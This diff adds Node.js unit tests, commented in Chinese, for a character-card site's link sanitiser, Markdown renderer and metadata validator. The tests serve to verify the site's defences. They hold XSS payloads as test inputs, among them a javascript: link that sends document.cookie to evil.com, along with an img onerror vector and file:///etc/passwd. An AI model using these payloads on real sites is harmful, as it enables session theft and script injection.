@@ -1,0 +1,372 @@
+/**
+ * scripts/lib.mjs 的单元测试。只用 Node 内置的 test runner，不需要 npm install。
+ *
+ *   node --test tests/
+ */
+import { test, describe } from 'node:test'
+import assert from 'node:assert/strict'
+import {
+  findUnsafeLinks,
+  isWebUrl,
+  localAssetPath,
+  renderMarkdown,
+  safeHref,
+  validateCharacter,
+} from '../scripts/lib.mjs'
+
+const BASE = 'https://github.com/MJorgin/aigirls-commons/blob/main/characters/demo-girl/'
+
+/* ------------------------------------------------------------- safeHref */
+
+describe('safeHref', () => {
+  test('放行 http、https 和 mailto', () => {
+    assert.equal(safeHref('https://example.com/a?b=1', BASE), 'https://example.com/a?b=1')
+    assert.equal(safeHref('http://example.com', BASE), 'http://example.com')
+    assert.equal(safeHref('mailto:a@b.com', BASE), 'mailto:a@b.com')
+  })
+
+  test('拒绝可执行协议', () => {
+    for (const href of [
+      'javascript:alert(1)',
+      'JavaScript:alert(1)',
+      'JAVASCRIPT:alert(1)',
+      'data:text/html,<script>alert(1)</script>',
+      'vbscript:msgbox(1)',
+      'file:///etc/passwd',
+      'blob:https://example.com/abc',
+    ]) {
+      assert.equal(safeHref(href, BASE), null, href)
+    }
+  })
+
+  test('没有 base 时保留锚点和站内路径', () => {
+    assert.equal(safeHref('#top'), '#top')
+    assert.equal(safeHref('/root'), '/root')
+  })
+
+  test('锚点和站内绝对路径有 base 时也保持原样', () => {
+    assert.equal(safeHref('#top', BASE), '#top')
+    assert.equal(safeHref('/root', BASE), '/root')
+    assert.equal(safeHref('//example.com/x', BASE), '//example.com/x')
+  })
+
+  test('相对路径按 base 解析成绝对地址', () => {
+    assert.equal(safeHref('../../LICENSE-ASSETS.md', BASE), 'https://github.com/MJorgin/aigirls-commons/blob/main/LICENSE-ASSETS.md')
+    assert.equal(safeHref('./sheet/a.webp', BASE), `${BASE}sheet/a.webp`)
+  })
+
+  test('无法解析的带协议地址直接拒绝', () => {
+    assert.equal(safeHref('http://', BASE), null)
+  })
+})
+
+/* -------------------------------------------------------- renderMarkdown */
+
+describe('renderMarkdown 链接安全', () => {
+  test('不安全协议的链接退化成纯文本，不产生 href', () => {
+    const html = renderMarkdown("[点我](javascript:location='//evil.com/?c='+document.cookie)")
+    assert.ok(!html.includes('href'), html)
+    assert.ok(!html.includes('javascript:'), html)
+    assert.ok(html.includes('点我'), html)
+  })
+
+  test('data: 和大写协议同样被拦', () => {
+    for (const md of ['[d](data:text/html,hi)', '[v](VBScript:msgbox)', '[j](JaVaScRiPt:alert)']) {
+      const html = renderMarkdown(md)
+      assert.ok(!html.includes('href'), md)
+    }
+  })
+
+  test('正常链接保留，并且 & 被转义', () => {
+    const html = renderMarkdown('[链接](https://example.com/a?b=1&c=2)')
+    assert.equal(html, '<p><a href="https://example.com/a?b=1&amp;c=2" rel="noreferrer">链接</a></p>')
+  })
+
+  test('相对链接按 linkBase 解析', () => {
+    const html = renderMarkdown('[许可](../../LICENSE-ASSETS.md)', { linkBase: BASE })
+    assert.ok(html.includes('href="https://github.com/MJorgin/aigirls-commons/blob/main/LICENSE-ASSETS.md"'), html)
+  })
+
+  test('裸 HTML 被转义', () => {
+    const html = renderMarkdown('<img src=x onerror=alert(1)>')
+    assert.equal(html, '<p>&lt;img src=x onerror=alert(1)&gt;</p>')
+  })
+
+  test('属性里的引号不会逃出 href', () => {
+    const html = renderMarkdown('[x](https://example.com/"onmouseover="alert(1))')
+    assert.ok(!html.includes('onmouseover="alert'), html)
+  })
+})
+
+describe('renderMarkdown 行内代码', () => {
+  test('行内代码里的链接和加粗不再被解析', () => {
+    const html = renderMarkdown('看 `[a](b)` 和 `**x**`')
+    assert.equal(html, '<p>看 <code>[a](b)</code> 和 <code>**x**</code></p>')
+  })
+
+  test('行内代码里的 HTML 仍然转义', () => {
+    assert.equal(renderMarkdown('`<b>`'), '<p><code>&lt;b&gt;</code></p>')
+  })
+
+  test('不成对的反引号保持原样', () => {
+    assert.equal(renderMarkdown('`abc'), '<p>`abc</p>')
+    assert.equal(renderMarkdown('``'), '<p>``</p>')
+  })
+
+  test('代码外的链接和加粗照常工作', () => {
+    assert.equal(renderMarkdown('**粗** [链](https://a.com)'), '<p><strong>粗</strong> <a href="https://a.com" rel="noreferrer">链</a></p>')
+  })
+})
+
+describe('renderMarkdown 结构', () => {
+  test('标题整体下移一级，站点顶部已有大标题', () => {
+    assert.equal(renderMarkdown('# 一级'), '<h2>一级</h2>')
+    assert.equal(renderMarkdown('## 二级'), '<h3>二级</h3>')
+  })
+
+  test('表格', () => {
+    const html = renderMarkdown('| a | b |\n| --- | --- |\n| 1 | 2 |')
+    assert.equal(
+      html,
+      '<div class="table-wrap"><table><thead><tr><th>a</th><th>b</th></tr></thead><tbody><tr><td>1</td><td>2</td></tr></tbody></table></div>'
+    )
+  })
+
+  test('任务列表', () => {
+    const html = renderMarkdown('- [x] 完成\n- [ ] 待办')
+    assert.ok(html.includes('<li class="task"><span class="box">☑</span>完成</li>'), html)
+    assert.ok(html.includes('<li class="task"><span class="box">☐</span>待办</li>'), html)
+  })
+
+  test('围栏代码块里的 HTML 被转义', () => {
+    const html = renderMarkdown('```\n<script>alert(1)</script>\n```')
+    assert.equal(html, '<pre><code>&lt;script&gt;alert(1)&lt;/script&gt;</code></pre>')
+  })
+
+  test('围栏代码块里的链接不会被渲染', () => {
+    const html = renderMarkdown('```\n[x](javascript:alert(1))\n```')
+    assert.ok(!html.includes('<a '), html)
+  })
+})
+
+/* ------------------------------------------------------- findUnsafeLinks */
+
+describe('findUnsafeLinks', () => {
+  test('找出不安全协议，忽略行内代码和围栏代码块', () => {
+    const md = [
+      '正文 [a](javascript:alert) 和 [b](https://ok.com)',
+      '行内 `[c](javascript:ok)`',
+      '```',
+      '[d](javascript:ok)',
+      '```',
+    ].join('\n')
+    assert.deepEqual(findUnsafeLinks(md), ['javascript:alert'])
+  })
+
+  test('没有不安全链接时返回空数组', () => {
+    assert.deepEqual(findUnsafeLinks('[a](https://x.com) [b](#top) [c](../d.md)'), [])
+  })
+
+  test('去重', () => {
+    assert.deepEqual(findUnsafeLinks('[a](javascript:x) [b](javascript:x)'), ['javascript:x'])
+  })
+})
+
+/* ------------------------------------------------------------ 路径工具 */
+
+describe('isWebUrl', () => {
+  test('接受 http(s)', () => {
+    assert.ok(isWebUrl('https://example.com'))
+    assert.ok(isWebUrl('http://example.com/a?b=1'))
+  })
+
+  test('拒绝其他协议、空格和非字符串', () => {
+    for (const v of ['javascript:alert(1)', 'ftp://example.com', 'https://example.com/a b', '', null, undefined, 42]) {
+      assert.equal(isWebUrl(v), false, String(v))
+    }
+  })
+})
+
+describe('localAssetPath', () => {
+  test('接受目录内的相对路径', () => {
+    assert.equal(localAssetPath('./a.webp'), 'a.webp')
+    assert.equal(localAssetPath('a/b.webp'), 'a/b.webp')
+  })
+
+  test('拒绝越界和带协议分隔符的路径', () => {
+    for (const v of ['../a.webp', 'a/../../b.webp', '/abs.webp', 'a//b.webp', 'https://x.com/a.webp', 'a%2Fb.webp', 42, null]) {
+      assert.equal(localAssetPath(v), null, String(v))
+    }
+  })
+})
+
+/* ------------------------------------------------------ validateCharacter */
+
+const VALID_META = {
+  id: 'demo-girl',
+  name: { zh: '示例娘', en: 'Demo-chan' },
+  aliases: ['别名'],
+  owner: { name: 'Example', company: 'Example Inc.', url: 'https://example.com', brandColor: '#112233' },
+  category: 'model',
+  origin: 'community',
+  status: 'stub',
+  since: '2026',
+  updated: '2026-01-01',
+  license: 'CC-BY-4.0',
+  palette: ['#112233', '#445566'],
+  glyph: '例',
+  tags: ['标签'],
+  summary: { zh: '一句话说清这是谁的形象、谁在做二创、是不是官方。' },
+  links: [{ label: '官方站点', url: 'https://example.com' }],
+  maintainers: [],
+}
+
+function makeEntry(meta = {}, rest = {}) {
+  return {
+    id: 'demo-girl',
+    dir: '/nonexistent/demo-girl',
+    readme: '设定卡正文。',
+    prompts: [],
+    works: [],
+    sheets: [],
+    ...rest,
+    meta: { ...VALID_META, ...meta },
+  }
+}
+
+const errorsOf = (entry) => validateCharacter(entry).errors
+
+describe('validateCharacter 基准', () => {
+  test('完整条目没有错误', () => {
+    assert.deepEqual(errorsOf(makeEntry()), [])
+  })
+
+  test('缺 character.json 时报错并提前返回', () => {
+    const res = validateCharacter({ id: 'demo-girl', meta: null, works: [], sheets: [], prompts: [], readme: '' })
+    assert.equal(res.errors.length, 1)
+    assert.match(res.errors[0], /缺少 character\.json/)
+  })
+
+  test('id 与目录名不一致', () => {
+    assert.ok(errorsOf(makeEntry({}, { id: 'other-girl' })).some((e) => /与目录名/.test(e)))
+  })
+})
+
+describe('validateCharacter 与 schema 对齐', () => {
+  test('未定义的顶层字段报错（拼错字段名不再静默通过）', () => {
+    const errors = errorsOf(makeEntry({ categor: 'model' }))
+    assert.ok(errors.some((e) => /未定义的字段：categor/.test(e)), errors)
+  })
+
+  test('未定义的嵌套字段报错', () => {
+    assert.ok(errorsOf(makeEntry({ name: { zh: '示例娘', jp: 'デモ' } })).some((e) => /name 有未定义的字段：jp/.test(e)))
+    assert.ok(errorsOf(makeEntry({ owner: { name: 'Example', site: 'x' } })).some((e) => /owner 有未定义的字段：site/.test(e)))
+    assert.ok(errorsOf(makeEntry({ summary: { zh: '一句话说清这是谁的形象、谁在做二创。', x: 1 } })).some((e) => /summary 有未定义的字段：x/.test(e)))
+  })
+
+  test('id 命名规则', () => {
+    assert.ok(errorsOf(makeEntry({ id: 'Demo_Girl' })).some((e) => /id 只能是/.test(e)))
+    assert.ok(errorsOf(makeEntry({ id: '-demo' })).some((e) => /id 只能是/.test(e)))
+    assert.deepEqual(errorsOf(makeEntry({ id: 'demo-girl-2' }, { id: 'demo-girl-2' })), [])
+  })
+
+  test('_template 目录豁免 id 规则', () => {
+    assert.deepEqual(errorsOf(makeEntry({ id: '_template' }, { id: '_template' })), [])
+  })
+
+  test('palette 最多 4 项', () => {
+    assert.ok(errorsOf(makeEntry({ palette: ['#111111', '#222222', '#333333', '#444444', '#555555'] })).some((e) => /palette 最多 4 项/.test(e)))
+  })
+
+  test('tags 最多 8 项', () => {
+    const tags = Array.from({ length: 9 }, (_, i) => `t${i}`)
+    assert.ok(errorsOf(makeEntry({ tags })).some((e) => /tags 最多 8 项/.test(e)))
+  })
+
+  test('summary.zh 至少 8 个字', () => {
+    assert.ok(errorsOf(makeEntry({ summary: { zh: '太短了' } })).some((e) => /summary\.zh 至少 8 个字/.test(e)))
+  })
+
+  test('tags 必须是字符串数组', () => {
+    assert.ok(errorsOf(makeEntry({ tags: '标签' })).some((e) => /tags 必须是字符串数组/.test(e)))
+    assert.ok(errorsOf(makeEntry({ tags: [1, 2] })).some((e) => /tags 必须是字符串数组/.test(e)))
+  })
+
+  test('owner.url 和 owner.brandColor 格式', () => {
+    assert.ok(errorsOf(makeEntry({ owner: { name: 'E', url: 'javascript:alert(1)' } })).some((e) => /owner\.url/.test(e)))
+    assert.ok(errorsOf(makeEntry({ owner: { name: 'E', brandColor: 'red' } })).some((e) => /owner\.brandColor/.test(e)))
+  })
+})
+
+describe('validateCharacter links', () => {
+  test('links[].url 必须是 http(s)', () => {
+    const errors = errorsOf(makeEntry({ links: [{ label: '恶意', url: 'javascript:alert(1)' }] }))
+    assert.ok(errors.some((e) => /links\[0\]\.url 必须是 http\(s\)/.test(e)), errors)
+  })
+
+  test('links[] 缺 label 报错', () => {
+    assert.ok(errorsOf(makeEntry({ links: [{ url: 'https://example.com' }] })).some((e) => /links\[0\] 缺少 label/.test(e)))
+  })
+
+  test('links[] 有未定义字段报错', () => {
+    assert.ok(errorsOf(makeEntry({ links: [{ label: 'a', url: 'https://a.com', title: 'x' }] })).some((e) => /未定义的字段：title/.test(e)))
+  })
+
+  test('links 不是数组时报错', () => {
+    assert.ok(errorsOf(makeEntry({ links: { label: 'a', url: 'https://a.com' } })).some((e) => /links 必须是数组/.test(e)))
+  })
+
+  test('正常的 links 通过', () => {
+    assert.deepEqual(errorsOf(makeEntry({ links: [{ label: 'a', url: 'https://a.com' }, { label: 'b', url: 'http://b.com' }] })), [])
+  })
+})
+
+describe('validateCharacter 正文链接安全', () => {
+  test('README 里的不安全协议链接报错', () => {
+    const errors = errorsOf(makeEntry({}, { readme: '正文 [点我](javascript:alert(1))' }))
+    assert.ok(errors.some((e) => /README\.md 里有不允许的链接协议/.test(e)), errors)
+  })
+
+  test('提示词里的不安全协议链接报错，并指明文件', () => {
+    const errors = errorsOf(
+      makeEntry({}, { prompts: [{ id: 'base', title: 'base', body: '[x](data:text/html,hi)' }] })
+    )
+    assert.ok(errors.some((e) => /prompts\/base\.md 里有不允许的链接协议/.test(e)), errors)
+  })
+
+  test('代码块里的同类写法不误报', () => {
+    const errors = errorsOf(makeEntry({}, { readme: '```\n[x](javascript:alert(1))\n```' }))
+    assert.deepEqual(errors, [])
+  })
+})
+
+describe('validateCharacter 资产', () => {
+  const asset = (over) => ({ id: 'a1', title: '图', attribution: 'named', author: '作者', source: 'https://example.com/post', ...over })
+
+  test('声明署名但没有 author 报错', () => {
+    assert.ok(errorsOf(makeEntry({}, { sheets: [asset({ author: '' })] })).some((e) => /声明了署名/.test(e)))
+  })
+
+  test('选择匿名却留着 author 报错', () => {
+    assert.ok(errorsOf(makeEntry({}, { sheets: [asset({ attribution: 'anonymous' })] })).some((e) => /选择了匿名/.test(e)))
+  })
+
+  test('缺原帖和 Issue 链接报错', () => {
+    assert.ok(errorsOf(makeEntry({}, { sheets: [asset({ source: undefined })] })).some((e) => /缺少原帖或投稿 Issue/.test(e)))
+  })
+
+  test('展示图片必须登记许可或授权', () => {
+    const errors = errorsOf(makeEntry({}, { sheets: [asset({ src: './a.webp' })] }))
+    assert.ok(errors.some((e) => /展示图片需登记作品许可/.test(e)), errors)
+  })
+
+  test('资产 id 跨作品和设定图不能重复', () => {
+    const errors = errorsOf(makeEntry({}, { sheets: [asset()], works: [asset()] }))
+    assert.ok(errors.some((e) => /资产 id 重复：a1/.test(e)), errors)
+  })
+
+  test('来源链接必须是 http(s)', () => {
+    const errors = errorsOf(makeEntry({}, { sheets: [asset({ source: 'javascript:alert(1)', issueUrl: undefined })] }))
+    assert.ok(errors.some((e) => /缺少原帖|必须是 http\(s\)/.test(e)), errors)
+  })
+})
